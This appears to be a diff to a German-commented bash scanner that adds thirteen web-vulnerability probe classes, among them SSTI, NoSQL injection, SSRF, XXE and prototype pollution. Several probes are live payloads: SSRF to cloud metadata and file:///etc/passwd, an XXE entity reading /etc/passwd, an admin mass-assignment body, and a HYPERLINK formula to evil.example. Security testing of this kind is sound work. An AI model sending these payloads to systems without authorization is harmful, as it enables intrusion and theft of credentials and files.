@@ -127,10 +127,79 @@ applies_rate_limit(){ _url "$1" '(login|signin|auth|reset|password|/token|/otp)'
 probe_rate_limit(){ local i; echo "## 8 schnelle Requests – Status je Antwort:"
   for i in $(seq 8); do al_curl "${2:-GET}" "$1" --data 'x=1' 2>/dev/null | grep -m1 -E '^HTTP/'; done; }
 
-# ------- mined: zusätzliche Klassen (abgegrenzt in eigener Datei) --------------
-source "$(dirname "${BASH_SOURCE[0]}")/classes-mined.sh"
-AL_ALL_CLASSES="$AL_ALL_CLASSES ssti crlf-injection nosql-injection mass-assignment jwt-weak cache-deception"
+# =============================================================================
+# Erweiterte Klassen (13). Gleicher Kontrakt wie oben, eigene Proben.
+# =============================================================================
 
-# ------- mined2: weitere Klassen (eigene Datei) --------------------------------
-source "$(dirname "${BASH_SOURCE[0]}")/classes-mined2.sh"
-AL_ALL_CLASSES="$AL_ALL_CLASSES ssrf xxe ldap-injection csv-injection prototype-pollution debug-endpoints api-key-in-url"
+# ------- ssti : Template-Ausdrücke im Parameter werden serverseitig ausgewertet
+applies_ssti(){ _hasp "$3" '(name|template|tpl|msg|message|text|title|greet|subject)' || _url "$1" '(greet|render|preview|template)'; }
+probe_ssti(){ echo "## Ausdruck {{7*7}} (erwartet: 49 statt Rohtext)"; al_curl GET "$(al_payload_url "$1" '%7B%7B7%2A7%7D%7D')"
+  echo '## Ausdruck ${7*7}'; al_curl GET "$(al_payload_url "$1" '%24%7B7%2A7%7D')"; }
+
+# ------- crlf-injection : Zeilenumbruch im Parameter landet im Response-Header
+applies_crlf_injection(){ _hasp "$3" '(lang|locale|redirect|next|return|ref|callback|header)' || _url "$1" '(setlang|/lang|redirect)'; }
+probe_crlf_injection(){ echo "## %0d%0a + eigener Header X-Alx-Injected"; al_curl GET "$(al_payload_url "$1" 'de%0d%0aX-Alx-Injected:%20yes')"; }
+
+# ------- nosql-injection : Query-Operatoren statt Werten werden akzeptiert -----
+applies_nosql_injection(){ _url "$1" '(/api/|find|query|search|lookup)' && { [ -n "$3" ] || [ "${2:-GET}" = POST ]; }; }
+probe_nosql_injection(){ local base="${1%%\?*}" name="${3%%,*}"; name="${name:-user}"
+  echo "## GET $name[\$ne]=alx (Operator statt Wert)"; al_curl GET "$base?${name}%5B%24ne%5D=alx"
+  echo "## POST JSON mit {\"\$ne\": null}"; al_curl POST "$base" -H 'Content-Type: application/json' --data "{\"$name\":{\"\$ne\":null}}"; }
+
+# ------- mass-assignment : Server übernimmt privilegierte Felder aus dem Body --
+applies_mass_assignment(){ [ "${2:-GET}" = POST ] && _url "$1" '(register|signup|/users|account|profile)'; }
+probe_mass_assignment(){ echo "## POST mit zusätzlichen Rechte-Feldern (isAdmin, role)"
+  al_curl POST "$1" -H 'Content-Type: application/json' --data '{"username":"alx-probe","isAdmin":true,"role":"admin"}'; }
+
+# ------- jwt-weak : ausgegebene JWTs ohne Signatur oder mit schwachen Claims ---
+applies_jwt_weak(){ _url "$1" '(token|jwt|/auth|login|session)'; }
+probe_jwt_weak(){ local r t; r="$(al_curl GET "$1")"; printf '%s\n' "$r"
+  for t in $(printf '%s' "$r" | grep -oE 'eyJ[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+\.?[A-Za-z0-9_-]*' | head -3); do
+    echo "## JWT dekodiert (Header | Payload)"
+    printf '%s | %s\n' "$(_b64url "${t%%.*}")" "$(t2="${t#*.}"; _b64url "${t2%%.*}")"; done; }
+_b64url(){ local s="${1//-/+}"; s="${s//_//}"; while [ $(( ${#s} % 4 )) -ne 0 ]; do s="$s="; done; printf '%s' "$s" | base64 -d 2>/dev/null; }
+
+# ------- cache-deception : statischer Suffix macht private Seite cachebar ------
+applies_cache_deception(){ _html "$1" && _url "$1" '(profile|account|settings|dashboard|/me($|\?))'; }
+probe_cache_deception(){ local base="${1%%\?*}"; echo "## Original"; al_curl GET "$1"
+  echo "## mit statischem Suffix /alx.css"; al_curl GET "${base%/}/alx.css"; }
+
+# ------- ssrf : Server ruft vom Client vorgegebene URLs ab --------------------
+applies_ssrf(){ _hasp "$3" '(url|uri|link|src|source|fetch|proxy|image|feed|webhook|callback)' || _url "$1" '(fetch|proxy|preview|webhook|import)'; }
+probe_ssrf(){ echo "## Cloud-Metadaten 169.254.169.254"; al_curl GET "$(al_payload_url "$1" 'http://169.254.169.254/latest/meta-data/')"
+  echo "## file:// Schema"; al_curl GET "$(al_payload_url "$1" 'file:///etc/passwd')"; }
+
+# ------- xxe : XML-Parser löst externe Entities auf ---------------------------
+applies_xxe(){ _url "$1" '(xml|soap|wsdl|parse|import)'; }
+probe_xxe(){ echo "## XML mit externer Entity auf /etc/passwd"
+  al_curl POST "$1" -H 'Content-Type: application/xml' \
+    --data '<?xml version="1.0"?><!DOCTYPE r [<!ENTITY alx SYSTEM "file:///etc/passwd">]><r><v>&alx;</v></r>'; }
+
+# ------- ldap-injection : Filter-Sonderzeichen verändern die LDAP-Suche -------
+applies_ldap_injection(){ _url "$1" '(ldap|directory|/people)' || _hasp "$3" '(^|,)(uid|cn|dn|filter)($|,)'; }
+probe_ldap_injection(){ echo "## Wildcard *"; al_curl GET "$(al_payload_url "$1" '%2A')"
+  echo "## Klammer bricht den Filter: alx)("; al_curl GET "$(al_payload_url "$1" 'alx%29%28')"; }
+
+# ------- csv-injection : Eingabe landet ungeschützt als Formel im CSV-Export --
+applies_csv_injection(){ _url "$1" '(\.csv($|\?)|export)'; }
+probe_csv_injection(){ echo '## Formel =HYPERLINK(...) als Wert'
+  al_curl GET "$(al_payload_url "$1" '%3DHYPERLINK(%22https%3A%2F%2Fevil.example%22%2C%22x%22)')"; }
+
+# ------- prototype-pollution : __proto__-Schlüssel verändern den Server-Zustand
+applies_prototype_pollution(){ [ "${2:-GET}" = POST ] && _url "$1" '(/api/|settings|config|prefs|merge)'; }
+probe_prototype_pollution(){ echo "## POST mit __proto__.alxpolluted"
+  al_curl POST "$1" -H 'Content-Type: application/json' --data '{"__proto__":{"alxpolluted":"yes"}}'
+  echo "## GET danach: taucht alxpolluted im Zustand auf?"; al_curl GET "$1"; }
+
+# ------- debug-endpoints : Management-/Debug-Routen ohne Schutz erreichbar ----
+applies_debug_endpoints(){ _url "$1" '/$'; }
+probe_debug_endpoints(){ local b p; b="$(_base)"
+  for p in /actuator /actuator/env /actuator/health /debug/vars /debug/pprof/ /_profiler /phpinfo.php /__debug__/; do
+    echo "## $p"; al_curl GET "$b$p"; done; }
+
+# ------- api-key-in-url : Zugangsdaten stehen im Query-String ----------------
+applies_api_key_in_url(){ _hasp "$3" '(api_?key|apikey|access_token|token|secret|auth|sig|key)'; }
+probe_api_key_in_url(){ echo "## Request wie gefunden (Credential im Query)"; al_curl GET "$1"
+  echo "## ohne Query zum Vergleich"; al_curl GET "${1%%\?*}"; }
+
+AL_ALL_CLASSES="$AL_ALL_CLASSES ssti crlf-injection nosql-injection mass-assignment jwt-weak cache-deception ssrf xxe ldap-injection csv-injection prototype-pollution debug-endpoints api-key-in-url"
